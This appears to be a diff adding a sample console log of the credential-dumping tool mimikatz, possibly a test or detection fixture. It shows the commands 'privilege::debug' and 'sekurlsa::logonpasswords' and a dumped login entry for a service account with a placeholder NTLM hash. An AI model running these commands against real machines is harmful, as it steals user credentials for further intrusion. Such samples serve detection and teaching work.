@@ -1,0 +1,25 @@
+  .#####.   mimikatz 2.2.0 (x64) #19041 Sep 19 2022 17:44:08
+ .## ^ ##.  "A La Vie, A L'Amour" - (oe.eo)
+ ## / \ ##  /*** Benjamin DELPY `gentilkiwi` ( benjamin@gentilkiwi.com )
+ ## \ / ##       > https://blog.gentilkiwi.com/mimikatz
+ '## v ##'       Vincent LE TOUX             ( vincent.letoux@gmail.com )
+  '#####'        > https://pingcastle.com / https://mysmartlogon.com ***/
+
+mimikatz(commandline) # privilege::debug
+Privilege '20' OK
+
+mimikatz(commandline) # sekurlsa::logonpasswords
+
+Authentication Id : 0 ; 1180342 (00000000:001202b6)
+Session           : Interactive from 1
+User Name         : svc_print
+Domain            : CORP
+Logon Server      : DC01
+	msv :
+	 [00000003] Primary
+	 * Username : svc_print
+	 * Domain   : CORP
+	 * NTLM     : 0123456789abcdef0123456789abcdef
+
+mimikatz(commandline) # exit
+Bye!
